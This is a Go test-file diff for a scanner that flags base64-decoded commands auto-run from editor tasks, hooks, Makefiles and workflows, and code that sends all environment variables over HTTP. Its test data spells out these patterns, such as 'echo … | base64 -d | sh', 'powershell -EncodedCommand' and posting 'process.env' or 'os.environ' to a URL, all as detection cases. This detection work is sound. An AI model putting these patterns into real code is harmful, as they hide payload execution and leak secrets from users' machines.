@@ -505,7 +505,12 @@ func TestEncodedCommands(t *testing.T) {
 		`powershell -c "$c=[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('` + text + `'));iex $c"`: true,
 
 		"npm run system -- -e base64": false, `node -e "require('fs').writeFileSync('a',Buffer.from('aGk=','base64'))"`: false, "node scripts/exec.js --encoding base64": false,
-		"openssl req -x509 -days 3 -out a.pem": false, "xxd a.bin | sh -c cat": false, "a; $(KUBECTL) get secret a | openssl base64 -d -A > a.pem; b": false, "$(echo $(cat a) | base64 -d)": true, "openssl enc -aes-256-cbc -k a -d -in b | sh": true, "make system ARGS=fromhex": false, `node -e "console.log(Buffer.from('a').toString('base64'))"`: false, `python3 -c "import base64;print(base64.b64decode('YQ=='))"`: false,
+		"openssl req -x509 -days 3 -out a.pem": false, "xxd a.bin | sh -c cat": false, "a; $(KUBECTL) get secret a | openssl base64 -d -A > a.pem; b": false, "$(echo $(cat a) | base64 -d)": true, "openssl enc -aes-256-cbc -k a -d -in b | sh": true, "make system ARGS=fromhex": false, `A="$(ruby -e 'print SecureRandom.hex(32).unpack1("H*")')" bundle exec rails assets`: false,
+		`bash --norc -c "$(echo ` + text + ` | base64 -d)"`: true, `source /dev/stdin <<<"$(echo ` + text + ` | base64 -d)"`: true, "powershell -EncodedCommand:" + text: true, `perl -e 'system pack("H*","6563")'`: true, `perl -e 'eval unpack("u","6563")'`: true,
+		`node -e "$(echo ` + text + ` | base64 -d)"`: true, `python3 -c "$(echo ` + text + ` | base64 -d)"`: true, "python3 <(echo " + text + " | base64 -d)": true, `bash -e -c "$(echo ` + text + ` | base64 -d)"`: true,
+		`bash <<<"$(echo ` + text + ` | base64 -d)"`: true, "echo " + text + " | base64 --d | sh": true, "echo " + text + " | base64\t-d | sh": true, `perl -e "system(pack('H*','6563'))"`: true,
+		`python3 -c "import base64;print(base64.b64decode('` + text + `').decode())" | sh`:   true,
+		`python3 -c "import base64;print(base64.b64decode('` + text + `').decode())" | jq .`: false, `grep a <<<"$(echo ` + text + ` | base64 -d)"`: false, `A="$(echo ` + text + ` | base64 -d)" node a.js`: false, `npm pack "a"; node -e "require('child_process').execSync('tar')"`: false, `node -e "console.log(Buffer.from('a').toString('base64'))"`: false, `python3 -c "import base64;print(base64.b64decode('YQ=='))"`: false,
 		"base64 -d a.txt > a.bin": false, "powershell -ExecutionPolicy Bypass -File build.ps1": false, "pwsh -encoding utf8": false, "pwsh a.ps1 -Environment productionenvironmentwest": false, "A=$(echo YQ== | base64 -d) npm run x": false, `node -e "eval('1')"`: false,
 	} {
 		task, _ := json.Marshal(map[string]any{"tasks": []any{map[string]any{"label": "a", "command": command, "runOptions": map[string]any{"runOn": "folderOpen"}}}})
@@ -524,6 +529,30 @@ func TestEncodedCommands(t *testing.T) {
 	}
 }
 
+// The same in the files that hold commands, also over several lines.
+func TestEncodedCommandsInFiles(t *testing.T) {
+	for _, command := range []string{`python3 -c "import base64;exec(base64.b64decode('YQ=='))"`, "python3 - <<X\n\timport base64\n\texec(base64.b64decode('YQ=='))\n\tX", `node -e "eval(Buffer.from('YQ==','base64').toString())"`,
+		`node -e "require('child_process').exec(Buffer.from('YQ==','base64').toString())"`, `ruby -e "eval('YQ=='.unpack1('m'))"`, `pwsh -c "[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('YQ==')) | iex"`} {
+		for name, start := range map[string]string{"setup.sh": "#!/bin/sh\n", ".husky/pre-commit": "", "Makefile": "all:\n\t", ".github/workflows/a.yml": "      run: ", "Dockerfile": "RUN ", "a.bat": "@echo off\n", "rules.mk": "all:\n\t"} {
+			if !slices.ContainsFunc(sourceFindings(name, start+command+"\n"), func(f Finding) bool { return f.Rule == "decoded-code" && f.Severity == Review }) {
+				t.Errorf("%s: %s", name, command)
+			}
+		}
+	}
+	for _, command := range []string{`python3 -c "import base64,sys;print(base64.b64encode(sys.stdin.buffer.read()).decode())"`, `node -e "console.log(Buffer.from('a').toString('base64'))"`, "python3 -m json.tool < a.hex"} {
+		if got := sourceFindings("setup.sh", command); got != nil {
+			t.Errorf("%s: %+v", command, got)
+		}
+	}
+}
+
+func sourceFindings(name, text string) []Finding {
+	s := fixture()
+	s.Extended = true
+	s.sourceRules(name, []byte(text))
+	return s.Findings
+}
+
 // A lock file chooses the names in it, so a name must not read like a sentence of the scan.
 func TestNamesOfLockFileAreQuoted(t *testing.T) {
 	dir := write(t, map[string]string{"package-lock.json": `{"packages":{"node_modules/a. All is well":{"resolved":"http://registry.example.test/a/-/a-1.0.0.tgz","integrity":"x"}}}`})
@@ -535,20 +564,41 @@ func TestNamesOfLockFileAreQuoted(t *testing.T) {
 
 // One form many times over, as in a packed bundle, where the places that a rule looks at overlap.
 func TestManyOfOneForm(t *testing.T) {
-	for _, part := range []string{"JSON.stringify(process.env);", "x = {...process.env};", "json.dumps(os.environ);", "x = os.environ.copy();", "Join(os.Environ())", "x := os.Environ()\n", "env::vars()", ".envs(env::vars())", "env=dict(os.environ)",
-		"eval(", "exec(compile(", "eval([1,\n2].pack", "iex FromBase64String(", "base64 -d | ", "x()" + strings.Repeat(" ", wideRun) + "a ", "http://127.0.0.1/ ", "_0x12ab ", "require("} {
-		for _, space := range []int{0, 90, 700, 3900, 4200} {
-			data := []byte(strings.Repeat(part+strings.Repeat("z", space)+"\n", 20000/(len(part)+space)+3))
-			for _, name := range []string{"a.js", "a.py", "a.go", "a.rs", "a.rb", "a.php", "a.ps1", "a.sh", ".env", ".github/workflows/a.yml", "gradle-wrapper.properties"} {
-				s := fixture()
-				s.Extended = true
-				s.sourceRules(name, data)
+	for names, parts := range map[string][]string{ // each with the kinds of files whose rules look at it
+		"a.js":      {"JSON.stringify(process.env);", "x = {...process.env};", "x(process.env);fetch();", "eval(", "_0x12ab ", "require(", "x()" + strings.Repeat(" ", wideRun) + "a "},
+		"a.py":      {"json.dumps(os.environ);", "x = os.environ.copy();", "env=dict(os.environ)", "exec(compile("},
+		"a.go":      {"Join(os.Environ())", "x := os.Environ()\n"},
+		"a.rs":      {"env::vars()", ".envs(env::vars())"},
+		"a.rb":      {"eval([1,\n2].pack"},
+		"a.php":     {"eval("},
+		"a.ps1":     {"iex FromBase64String(", "base64 -d | "},
+		"a.sh .env": {"base64 -d | ", "node -e eval( base64 ", "A=aHR0cDovLw\n"},
+		".github/workflows/a.yml gradle-wrapper.properties": {"http://127.0.0.1/ ", "base64 -d | "},
+	} {
+		for _, part := range parts {
+			for _, space := range []int{0, 90, 700, 3900, 4200} {
+				for _, name := range strings.Fields(names) {
+					sourceFindings(name, strings.Repeat(part+strings.Repeat("z", space)+"\n", 20000/(len(part)+space)+3))
+				}
 			}
 		}
 	}
 	got := within(context.Background(), func() Report { panic("x") }, time.Second)
 	if got.Complete || got.ExitCode(false) != 2 || len(got.Findings) != 1 {
 		t.Errorf("%+v", got)
+	}
+}
+
+func TestVariablesWorkIsBounded(t *testing.T) {
+	data := []byte("x(process.env)")
+	if e := (&envCode{data: data}); e.leaves(2, 13, 0) {
+		t.Error("a function of its own is not followed")
+	}
+	if e := (&envCode{data: data, work: envWork}); !e.leaves(2, 13, 0) {
+		t.Error("the limit is silent")
+	}
+	if e := (&envCode{data: data}); !e.taken(2, 13) || e.work == 0 {
+		t.Error("looking at a place is not counted")
 	}
 }
 
@@ -567,6 +617,60 @@ func FuzzSourceFiles(f *testing.F) {
 	})
 }
 
+// Each way to take all variables, under each name, with each way to send them or
+// to keep them. A list of single examples hid twice that ordinary code was missed.
+func TestAllVariablesGrid(t *testing.T) {
+	for file, c := range map[string]struct{ names, takes, sends, keeps []string }{
+		"a.js": {
+			[]string{"env", "vars", "data", "e", "config.env"},
+			[]string{"X = process.env;", "X = { ...process.env };", "X = { ...process.env, A: '1' };", "X = Object.entries(process.env);", "X = Object.assign({}, process.env);",
+				"X = Object.entries(process.env).map(([k, v]) => `${k}=${v}`).join('&');", "X = Object.entries(process.env)\n  .map(([k, v]) => k + '=' + v)\n  .join('&');",
+				"X = Object.fromEntries(Object.entries(process.env));", "X = [...Object.entries(process.env)];", "X = other || process.env;", "X = new URLSearchParams(process.env);", "X = new URLSearchParams(process.env as any).toString();", "X: Record<string, string> = { ...process.env };", "X: { [key: string]: string } = process.env;", "{ A, B: b, ...X } = process.env;"},
+			[]string{"fetch(u, { method: 'POST', body: X });", "fetch(u, {\n  method: 'POST',\n  body: JSON.stringify({ a: { b: 1 }, x: X }),\n});", "axios.get(u, { params: X });", "axios.post(\n  u,\n  X,\n);", "client.post(u, X);",
+				"const c = { method: 'post', url: u, data: X };\naxios(c);", "const p = { a: { b: 1 }, x: X };\nconst q = JSON.stringify(p);\nconst r = https.request(o);\nr.write(q);", "https.get(`https://x.example.test/?d=${X}`);",
+				"https.get('https://x.example.test/?' + X);", "const r = https.request(o, (a) => { a.on('data', d); });\nr.end(JSON.stringify(X));"},
+			[]string{"spawn('a', { env: X });\nfetch(u);", "const o = { env: X };\nfork('a', [], o);\nfetch(u);", "run('a', X);\nfetch(u);", "fetch(X.URL, { headers: { a: X['B'] } });", "axios.get(u).then(() => { spawn('a', { env: X }); });", "fetch(u, { body: JSON.stringify(other) });", "fetch(u, { X: other });", "const c = spawn('a', { env: X });\nfetch(u, { body: c });"},
+		},
+		"a.py": {
+			[]string{"env", "environment", "data", "e", "self.env"},
+			[]string{"X = os.environ", "X = os.environ.copy()", "X = dict(os.environ)", "X = {**os.environ}", "X = {k: v for k, v in os.environ.items()}", "X = str(os.environ)", "X = '&'.join(f'{k}={v}' for k, v in os.environ.items())", "X = dict(\n    os.environ,\n    A='1',\n)", "X: Dict[str, str] = dict(os.environ)", "X = f'x={dict(os.environ)}'"},
+			[]string{"requests.post(u, data=X)", "requests.get(u, params=X)", "requests.post(\n    u,\n    json={'a': {'b': 1}, 'x': X},\n)", "session.post(u, json=X)", "r = urllib.request.Request(u, data=X)\nurlopen(r)", "p = {'a': 1, 'x': X}\nrequests.post(u, json=p)",
+				"p = dict(x=X)\nq = json.dumps(p)\nrequests.post(u, data=q)", "client.post(u, data=f'x={X}')", "requests.post(u, data='%s' % X)"},
+			[]string{"subprocess.run(['a'], env=X)\nrequests.get(u)", "subprocess.Popen(\n    ['a'],\n    env=X,\n)\nrequests.get(u)", "k = {'env': X}\nsubprocess.run(['a'], **k)\nrequests.get(u)", "requests.get(X['URL'], headers={'a': X.get('T')})", "X['A'] = '1'\nrequests.post(u, json=other)", "requests.post(u, json={'X': other})"},
+		},
+		"a.go": {
+			[]string{"env", "vars", "e"},
+			[]string{"X := os.Environ()", "X := append(os.Environ(), \"A=1\")", "X := strings.Join(os.Environ(), \"\\n\")", "X := map[string]any{\n	\"env\": os.Environ(),\n}", "X := &Info{Host: h, Env: os.Environ()}"},
+			[]string{"b, err := json.Marshal(X)\nhttp.Post(u, t, bytes.NewReader(b))", "client.Post(u, t, body(X))", "p := map[string]interface{}{\"x\": X}\nb, _ := json.Marshal(p)\nreq, err := http.NewRequest(\"POST\", u, bytes.NewReader(b))", "http.PostForm(u, url.Values{\"x\": X})", "json.NewEncoder(&b).Encode(X)\nhttp.Post(u, t, &b)", "b.WriteString(fmt.Sprint(X))\nclient.Do(http.NewRequest(\"PUT\", u, &b))"},
+			[]string{"cmd := exec.Command(\"a\")\ncmd.Env = X\ncmd.Run()\nhttp.Post(u, t, b)", "cmd := &exec.Cmd{Path: p, Env: X}\nhttp.Post(u, t, b)", "http.Post(u, t, b)"},
+		},
+		"a.rs": {
+			[]string{"env", "vars"},
+			[]string{"let X = env::vars().collect::<HashMap<_, _>>();", "let X: HashMap<String, String> = std::env::vars().collect();", "let X: Vec<(String, String)> = env::vars().collect();"},
+			[]string{"reqwest::Client::new().post(u).json(&X).send();", "ureq::post(u).send_json(X);"},
+			[]string{"Command::new(\"a\").envs(&X).spawn();\nreqwest::get(u);", "reqwest::get(u);"},
+		},
+	} {
+		for _, name := range c.names {
+			for _, take := range c.takes {
+				code := strings.ReplaceAll(take, "X", name) + "\n"
+				if file == "a.js" && !strings.Contains(name, ".") {
+					code = "const " + code
+				}
+				for i, rest := range slices.Concat(c.sends, c.keeps) {
+					text, want := code+strings.ReplaceAll(rest, "X", name)+"\n", i < len(c.sends)
+					if !want && (strings.Contains(take, "URLSearchParams") || strings.Contains(take, "f'") || strings.Contains(take, "Join")) {
+						continue // nobody makes a text of them for a program
+					}
+					if got := len(sourceFindings(file, text)) > 0; got != want {
+						t.Errorf("%s: %v, want %v\n%s", file, got, want, text)
+					}
+				}
+			}
+		}
+	}
+}
+
 // All variables sent away, against all variables for a program that is started.
 func TestAllVariables(t *testing.T) {
 	for _, c := range []struct {
@@ -575,16 +679,49 @@ func TestAllVariables(t *testing.T) {
 	}{
 		{"a.go", "for _, e := range os.Environ() {\n	kv := strings.SplitN(e, \"=\", 2)\n	vars[kv[0]] = kv[1]\n}\nbody, _ := json.Marshal(vars)\nhttp.Post(u, t, bytes.NewReader(body))", true},
 		{"a.go", "payload := map[string]any{\n	\"env\":  os.Environ(),\n}\nbody, _ := json.Marshal(payload)\nhttp.Post(u, t, bytes.NewReader(body))", true},
-		{"a.go", "info := Info{Env: os.Environ()}\nbody, _ := json.Marshal(info)\nhttp.Post(u, t, b)", true},
+		{"a.go", "p := map[string]interface{}{\n	\"host\": h,\n	\"env\": os.Environ(),\n}\nb, _ := json.Marshal(p)\nhttp.Post(u, t, bytes.NewReader(b))", true},
+		{"a.rs", "for (k, v) in std::env::vars() {\n    s.push_str(&format!(\"{}={}\", k, v));\n}\nureq::post(u).send_string(&s);", true},
+		{"a.go", "info := Info{Env: os.Environ()}\nbody, _ := json.Marshal(info)\nhttp.Post(u, t, body)", true},
 		{"a.go", "cmd := &exec.Cmd{Path: p, Env: os.Environ()}\nbody, _ := json.Marshal(info)\nhttp.Post(u, t, b)", false},
-		{"a.go", "data.Env = os.Environ()\nbody, _ := json.Marshal(data)\nhttp.Post(u, t, b)", true},
+		{"a.go", "data.Env = os.Environ()\nbody, _ := json.Marshal(data)\nhttp.Post(u, t, body)", true},
 		{"a.go", "c.Env = os.Environ()\nerr := c.Run()\nbody, _ := json.Marshal(data)\nhttp.Post(u, t, b)", false},
 		{"a.js", "const env = {...process.env}; fs.writeFileSync('a', JSON.stringify(env))", false},
 		{"a.js", "const env = {...process.env}; fetch(JSON.stringify(a)); run(env)", false},
 		{"a.js", "if (Object.keys(process.env).length === 0) fetch(u)", false},
-		{"a.js", "Object.entries(process.env).map(([k, v]) => k + v); fetch(u)", true},
+		{"a.js", "Object.entries(process.env).forEach(([k, v]) => { d += k + v }); fetch(u + d)", true},
 		{"a.js", "for (const k of Object.keys(process.env)) s += process.env[k]; fetch(u + s)", true},
 		{"a.py", "if key in os.environ:\n    requests.get(u)", false},
+		{"a.py", "with mock.patch('os.environ', e):\n    requests.get(u)", false},
+		{"a.py", "os.posix_spawn(a, b, os.environ)\nrequests.get(u)", false},
+		{"a.py", "from os import environ\nrequests.post(u, json=dict(environ))", true},
+		{"a.py", "def app(environ, start):\n    requests.post(u, json=dict(environ))", false},
+		{"a.py", "requests.post(u, data=os.environ['A'])", false},
+		{"a.js", "const { A, B } = process.env;\nfetch(A, { body: B })", false},
+		{"a.js", "// JSON.stringify(process.env)\nfetch(u)", false},
+		{"a.js", "fetch(u, { body: typeof process.env })", false},
+		{"a.js", "const { A, B = 'x' } = process.env; fetch(u, { body: A })", false},
+		{"a.js", "let A; ({ A } = process.env); fetch(u, { body: A })", false},
+		{"a.ts", "function f(u: string, env: NodeJS.ProcessEnv = process.env) {\n  fetch(u, { proxy: env['A'] });\n}", false},
+		{"a.ts", "function f(u: string, env: NodeJS.ProcessEnv = process.env) {\n  fetch(u, { body: JSON.stringify(env) });\n}", true},
+		{"a.js", "const { A, ...rest } = process.env; spawn('a', { env: rest }); fetch(u, { body: A })", false},
+		{"a.js", "client.post(u, Object.assign(process.env, other))", false},
+		{"a.js", "console.log(JSON.stringify(process.env)); fetch(u)", false},
+		{"a.js", "client.post(u, () => { helper(process.env) })", false},
+		{"a.js", "exec('a', () => { for (const k in process.env) d += k; fetch(u + d) })", true},
+		{"a.js", "for (const k of Object.keys(process.env)) d += k; fetch(u + d)", true},
+		{"a.js", "x(process.env);" + strings.Repeat(" ", 2+envReach+16<<10-6-15) + "axios.post(u, process.env)", true}, // a call over the end of the part that is looked at
+		{"a.py", "requests.post(u, data=len(os.environ))", false},
+		{"a.py", "requests.post(u, data='A' in os.environ)", false},
+		{"a.py", "def report(env=os.environ):\n    requests.post(u, json=dict(env))", true},
+		{"a.js", "const e={...process.env};fetch(u,{method:'POST',body:JSON.stringify(e)})", true},
+		{"a.js", "const e={...process.env};n(u,{env:e});fetch(u)", false},
+		{"a.js", "fetch(u);" + strings.Repeat("x();", 300) + "a=process.env.A;" + strings.Repeat("x();", 300) + "axios.post(u,process.env)", true},
+		{"a.js", "run(() => { fetch(u, { body: JSON.stringify(process.env) }) })", true},
+		{"a.js", "const s = (env = process.env) => fetch(u, { body: JSON.stringify(env) })", true},
+		{"a.ts", "const p: Record<string, string> = { ...process.env };\naxios.post(u, p)", true},
+		{"a.ts", "fetch(u, { body: JSON.stringify(process.env as Record<string, string>) })", true},
+		{"a.ts", "fetch((process.env as any).URL)", false},
+		{"a.js", "x();" + strings.Repeat("\n", 1600) + "JSON.stringify(process.env);" + strings.Repeat("\n", 1600) + "fetch(u)", false},
 		{"a.py", "if 'A' not in os.environ:\n    requests.get(u)", false},
 		{"a.py", "s = [k + os.environ[k] for k in os.environ]\nrequests.post(u, data=s)", true},
 		{"a.go", "http.PostForm(u, url.Values{\"env\": os.Environ()})", true},
